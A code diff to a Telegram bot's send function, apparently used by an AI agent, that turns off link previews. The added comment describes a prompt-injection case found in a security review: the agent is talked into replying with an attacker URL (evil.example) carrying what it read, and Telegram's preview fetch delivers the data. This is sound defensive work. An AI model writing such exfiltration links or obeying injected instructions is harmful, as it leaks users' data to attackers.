@@ -374,6 +374,11 @@ async function send(chatId: string, text: string, extra?: Record<string, unknown
   return api(botToken, "sendMessage", {
     chat_id: Number(chatId) || chatId,
     text: outboundText(text, isGroupChat(chatId)),
+    // No link previews, ever. Telegram's servers fetch a preview of any
+    // address in a message, with nobody clicking, so a reply the claw was
+    // talked into writing ("…see https://evil.example/?d=<what it read>")
+    // delivered what it read to that site (security review, 9 Dec 2026).
+    link_preview_options: { is_disabled: true },
     ...extra,
   });
 }
